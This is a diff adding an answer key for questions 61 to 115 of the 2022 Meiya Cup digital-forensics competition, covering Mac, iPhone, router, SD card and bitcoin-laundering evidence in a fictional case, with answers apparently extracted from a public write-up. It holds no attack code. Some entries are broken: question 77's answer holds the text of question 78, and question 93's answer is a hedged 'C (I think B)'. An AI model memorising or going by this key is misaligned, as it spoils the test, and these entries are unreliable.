+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第61题",
+      "number": 61,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 王景浩的计算机有多少个 ‘聚焦’ 的搜索记録 (Spotlight Search) ? (以阿拉伯数字回答) (1分)",
+      "answer": "12",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第62题",
+      "number": 62,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 当用户设置了自动登录 (Auto Login) 后，王景浩计算机的操作系统会产生哪个档案? (2分) A. manifest.plist B. info.plist C. PasswordPanel.strings D. kcpassword",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第63题",
+      "number": 63,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题]王景浩计算机的登录密码 (Login Password) 是什么? (2分) A. 1qa@WS3ed B. 3ed$RF5tg C. 5tg^YH7uj D. 2ws$RF6yh",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第64题",
+      "number": 64,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 在王景浩的计算机里，他最后使用哪个电邮地址登录 ‘iCloud’ 账号? (2分) A. kinghoo0w0@gmail.com B. wonghoo588@yahoo.com C. kingho726@aol.com D. kinghoo0w0@yahoo.com",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第65题",
+      "number": 65,
+      "points": 0,
+      "category": "mobile",
+      "question": "[多选题] 王景浩计算机里的手机备份 (iTunes Backup) 包含哪些iOS版本? (2分) A. 12.5.6 B. 15.4 C. 15.5 D. 16.0.3",
+      "answer": "AC",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第66题",
+      "number": 66,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 王景浩曾经将一台 iPhone 6 连接他的计算机，请问它最后的连接时间是什么? (以时区 UTC+8回答) (如答案为 2022-12-29 16:01:59，需回答 20221229160159) (2分)",
+      "answer": "20221021181451",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第67题",
+      "number": 67,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 苹果手机备份的密码 (iTunes Backup Encryption Password) 会记录在什么档案? (2分) A. Info.plist B. privacy.json C. Manifest.plist D. PasswordPanel.strings",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第68题",
+      "number": 68,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 以下哪种工具可以用作破解密码? (1分) A. Passware B. John The Ripper C. HashCat D. Password Recovery Toolkit",
+      "answer": "ABCD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第69题",
+      "number": 69,
+      "points": 0,
+      "category": "mobile",
+      "question": "[多选题] 通过 ‘hashcat’ 破解 ‘iTunes Backup’ 密码需要制订一个 ‘txt’ 档案，若该备份的手机iOS版 本是10以上，需要按照下列哪个提示字符 (String) 的数据去制订这个 ‘txt’ 档案? (3分) A. WPKY B. ITER C. SALT D. DPIC E. DPSL",
+      "answer": "ABCDE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第70题",
+      "number": 70,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 王景浩采用了4位数字加密了他的iPhone XR的备份，分析它的密码是什么? (以阿拉伯数字 回答) (3分)",
+      "answer": "2022",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第71题",
+      "number": 71,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 最后一次连上王景浩计算机的3D打印机的 IP 地址是什么? (不要输入答案中的 ‘.’，以阿拉伯 数字回答) (2分)",
+      "answer": "1014140",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第72题",
+      "number": 72,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 3D打印机最后一次在王景浩的计算机尝试打印的时间? (以时区UTC+8回答) (2分)",
+      "answer": "20221020162806",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第73题",
+      "number": 73,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 最后一次经由王景浩计算机打印的3D图档案名字是什么? (2分) A. CE3_balljoint_extender.gcode B. um3-penguin-real-mini-keychain-merged-tpu.gcode C. CE3_Prancer.gcode D. CE3_2020-psu-atx-mount.gcode",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第74题",
+      "number": 74,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 王景浩计算机的Safari浏览器的默认搜索引擎 (Default Search Engine) 是什么? (2分) A. 百度 B. 谷歌 C. 360 D. Safari",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第75题",
+      "number": 75,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 分析王景浩计算机的数据，王景浩的比特币钱包 (Bitcoin Wallet) 地址是什么? (2分) A. bc1quw… …zpzjzt B. bc1qm… …5f7n9g C. bc1q79… …h4sq52 D. bc1qsl… …je7hkk",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第76题",
+      "number": 76,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] AGC公司员工 ‘Carson’ 有一个由公司发给他的电邮账户，分析王景浩的计算机数据并找出 ‘Carson’ 的电邮账户密码。 (2分) A. AGC2020@pw B. AGC2012@PW C. AGC2020@hkg D. AGC2021@PW",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第77题",
+      "number": 77,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 王景浩曾经冒充AGC公司员工 ‘Carson’ 发送电邮给AGC 客户，这封电邮的 ‘Message-ID’ 是什么? 回答它的首８位数值。(以大写英文和阿拉伯数字回答，如 4GEF90GD) (2分)",
+      "answer": "78.[多选题] 王景浩采用计算机里的哪种工具进入和盗取AGC公司的数据? (2分)",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第79题",
+      "number": 79,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 王景浩在AGC公司盗取了下列什么类型的档案? (2分) A. ost B. xlsx C. jpg D. docx",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第80题",
+      "number": 80,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 王景浩的计算机于2022年9月29日曾经接上一个虚拟专用网络 (Virtual Private Network - VPN)，这个VPN的IP地址是什么? (不要输入答案中的 ‘.’，以阿拉伯数字回答) (2分)",
+      "answer": "61238217108",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第81题",
+      "number": 81,
+      "points": 0,
+      "category": "mobile",
+      "question": "[填空题] 装置 ‘「KingHoo」的iPhone’ 的蓝牙媒体访问控制地址 (MAC Address) 是什么? (不要输 入答案中的 ‘：’ 或 ‘-’ ，以大写英文及阿拉伯数字回答) (1分)",
+      "answer": "C81EE74AF933",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第82题",
+      "number": 82,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 王景浩何时将 ‘小宝’ 加为iPhone XR的手机联络人 (Contact) ? (以时区UTC +8回答) (1分) A. 2022年07月14日 B. 2022年07月15日 C. 2022年07月16日 D. 2022年07月17日 E. 2022年07月18日",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第83题",
+      "number": 83,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 王景浩的iPhone XR显示他的汇丰银行户口于2022年9月19日收到多少存款? (1分) A. HKD298.8 B. HKD344.7 C. HKD396 D. HKD543 E. HKD465.1",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第84题",
+      "number": 84,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 王景浩的iPhone XR没有收藏 (Bookmark) 哪家音响品牌的网页? (1分) A. KEF B. EDIFIER C. BOSE D. YAMAHA E. Bowers & Wilkins",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第85题",
+      "number": 85,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 王景浩的iPhone XR手机记录了他曾于2022年8月26日试飞无人机， 当天试飞的地点在哪 里? (2分) A. 大埔海滨 B. 启德 C. 数码港 D. 西环 E. 将军澳",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第86题",
+      "number": 86,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 王景浩于2022年8月26日试飞无人机的总飞行时间 (Total Flight Time) 多久? (2分) A. 6分58秒 B. 8分10秒 C. 9分6秒 D. 11分1秒 E. 15分33秒",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第87题",
+      "number": 87,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 王景浩用 iPhone XR 拍了一张照片’IMG_0012.HEIC’，那照片什么地方曾被修改? (3分) A. 拍摄时间 B. 经纬度 C. 时区 D. 档案名称 E. 拍摄装备",
+      "answer": "AB",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第88题",
+      "number": 88,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 承上题，那张照片修改后的经纬度是什么? (不要输入答案中的 ‘.’，将经纬度合并回答。 如 22.2846135 114.1739116，需回答 2228461351141739116) (3分)",
+      "answer": "2286249931134190938",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第89题",
+      "number": 89,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼草莓 (Raspberry) 计算机操作系统的主机名称 (hostname) 是什么? (1分) A. OpenWrt B. admin C. root D. AsusRt E. DDwrt",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第90题",
+      "number": 90,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[多选题] 以下哪项对于朗尼草莓计算机操作系统的描述是正确的? (2分) A. LAN地址是 192.168.1.24 B. 提供点对点隧道协议 (Point-to-Point Tunneling Protocol - PPTP) VPN服务 C. WIFI登录密码为’OpenWrt’ D. 提供网络时间协议 (NTP) 服务 E. 时区设置相等于UTC+8",
+      "answer": "AE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第91题",
+      "number": 91,
+      "points": 0,
+      "category": "server_linux",
+      "question": "[多选题] 承上题，‘VPN’ 服务器的IP地址及端口 (Port) 是什么? (2分) A. IP地址 61.238.217.108 B. IP地址 192.168.8.1 C. IP地址 103.10.12.106 D. 端口 33248 E. 端口 1194 F. 端口 1701",
+      "answer": "AE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "server_linux"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第92题",
+      "number": 92,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[填空题] 朗尼草莓计算机操作系统设定了一个档案来储存系统的 ‘log_file’ ，档案名称是什么? (不要 输入 ‘.’，以大写英文及阿拉伯数字回答。如 Cat10.jpg，需回答CAT10JPG) (2分)",
+      "answer": "SYSLOG",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第93题",
+      "number": 93,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 承上题，检视上述的档案，当中有几个IP地址曾经成功登录这个系统的 ‘VPN’ 服务? (3分) A. 1 B. 2 C. 3 D. 4 E. 0",
+      "answer": "C（我觉得是B）",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第94题",
+      "number": 94,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 承上题，检视上述的档案，当中有几个IP地址曾经尝试以 ‘root’ 登入装置但因密码错误而不 成功? (2分) A. 2 B. 4 C. 5 D. 6 E. 8",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第95题",
+      "number": 95,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 根据装置的过往记录，‘log_file’ 是设在 ‘usr/rooney/’ 的哪个已被删除的子文件夹里 (Sub Directory)? (以大写英文回答) (3分)",
+      "answer": "RECORD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第96题",
+      "number": 96,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 王景浩 SD 记忆卡 (SD Memory Card) 的储存容量有多少个字节 (Byte) ? (以阿拉伯数字回 答) (1分)",
+      "answer": "8004304896",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第97题",
+      "number": 97,
+      "points": 0,
+      "category": "disk",
+      "question": "[单选题] 检视记忆卡上硬盘分区表 (Partition Table) 资讯，记忆卡共有多少个分区 (Partition) ? (1 分) A. 1 B. 2 C. 3 D. 4 E. 0",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "disk"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第98题",
+      "number": 98,
+      "points": 0,
+      "category": "disk",
+      "question": "[单选题] 检视记忆卡上硬盘分区表资讯，第二个分区的分区代码 (Partition Code) 是什么? (1分) A. 07 B. AF C. 0C D. 2B E. 01",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "disk"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第99题",
+      "number": 99,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 记忆卡的档案不能被读取，记忆卡受损的原因包括? (2分) A. 目录项结构 (Directory Entry) 受损 B. 启动扇区表 (Master Boot Record) 受损 C. 文件分配表 (File Allocation Table - FAT) 受损 D. 引导扇区 (Boot Sector) 受损 E. 以上各项皆是",
+      "answer": "AD",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第100题",
+      "number": 100,
+      "points": 0,
+      "category": "mixed",
+      "question": "[填空题] 承上题，通过分析及手动恢复还原，记忆卡里有多少个出錯的情况出现? (以阿拉伯数字回 答) (3分)",
+      "answer": "8",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第101题",
+      "number": 101,
+      "points": 0,
+      "category": "mixed",
+      "question": "[多选题] 记忆卡第一个文件系统 (File System) 中有一个图片档案，它的SHA-256哈希值是 ‘F7E003781456D2E01CFE0EB46988D5BB433ADF9841164BBB90BAC67C0C9B21AF’。该档案显示 了哪些影像? (2分) A. 人 B. 山 C. 汽车 D. 交通灯 E. 天空",
+      "answer": "BE",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第102题",
+      "number": 102,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 检视记忆卡的数据，在2022年10月9日约中午12时5分至12时15分之间的录像 (Video) 中，曾经出现哪一个IP地址? (2分) A. 61.238.217.108 B. 155.137.190.123 C. 192.168.1.66 D. 185.200.100.242 E. 213.104.156.111",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第106题",
+      "number": 106,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼的计算机有什么软件可以创建比特币钱包 (Bitcoin Wallet)? (1分) A. MetaMask B. Electrum C. Trezor D. 以上皆非",
+      "answer": "B",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第107题",
+      "number": 107,
+      "points": 0,
+      "category": "mobile",
+      "question": "[填空题] 朗尼通过比特币替王景浩清洗黑钱，分析朗尼的计算机及手机，朗尼收取王景浩黑钱的比 特币地址 (Bitcoin Address) 是什么? (以大写英文及阿拉伯数字回答) (1分)",
+      "answer": "BC1Q0R0L3LH63WY865CD560KN3UHJQRWGGVTY4ZJ8N",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第108题",
+      "number": 108,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 朗尼收取王景浩多少比特币作为清洗黑钱的费用? (1分) A. 1% B. 4% C. 7% D. 10% E. 15%",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第109题",
+      "number": 109,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼的计算机里有一个没被加密的比特币钱包，它的回复种子 (Recovery Seed) 不包含哪 一个英文字? (1分) A. oppose B. area C. twice D. roast",
+      "answer": "D",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第110题",
+      "number": 110,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼的计算机里有多少个加密了 (Encrypted) 的比特币钱包? (1分) A. 1 B. 2 C. 3 D. 4 E. 5",
+      "answer": "E",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第111题",
+      "number": 111,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼将加密了的比特币钱包的密码存在他计算机的一个档案里，这个档案的副档名是什么? (以大写英文及阿拉伯数字回答) (3分) A. DMG B. PDF C. ASD D. ZIP E. PNG",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第112题",
+      "number": 112,
+      "points": 0,
+      "category": "mobile",
+      "question": "[单选题] 朗尼在手机里有一个加密了的比特币钱包，他采用什么应用程序把该钱包里的黑钱转换成 另一种加密货币? (2分) A. Safepal B. Metamask C. Changelly D. Opensea",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mobile"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第113题",
+      "number": 113,
+      "points": 0,
+      "category": "mixed",
+      "question": "[单选题] 承上题，这次转换加密货币的日期和时间是什么? (以时区UTC+8回答) (2分) A. 2022-10-07 10:29时 B. 2022-10-07 11:06时 C. 2022-10-07 11:07时 D. 2022-10-07 13:54时",
+      "answer": "C",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "mixed"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第114题",
+      "number": 114,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题]朗尼在计算机里采用什么浏览器 (Browser) 及在什么日期时间在他的计算机安装 ‘MetaMask’ ? (以时区UTC+8回答) (1分) A. Chrome 2022-08-25 12:35时 B. Chrome 2022-10-07 14:29时 C. Firefox 2022-08-25 12:35时 D. Firefox 2022-10-07 14:29时",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
+      "modalities": [
+        "computer_windows"
+      ]
+    },
+    {
+      "event": "美亚杯 2022",
+      "platform": "domestic_comprehensive",
+      "title": "美亚杯 2022 第115题",
+      "number": 115,
+      "points": 0,
+      "category": "computer_windows",
+      "question": "[单选题] 朗尼在计算机里所创建的非同质化通证 (Non-Fungible Token - NFT) 使用哪一个种区块 链 (Blockchain) 技术? (1分) A. Ethereum B. Polygon C. Solana D. Arbitrum E. Klaytn",
+      "answer": "A",
+      "answer_source": "public MeiyaCup-wp PDF text extraction",
+      "confidence": "medium",
+      "writeup_path": "2022美亚团队wp.pdf",
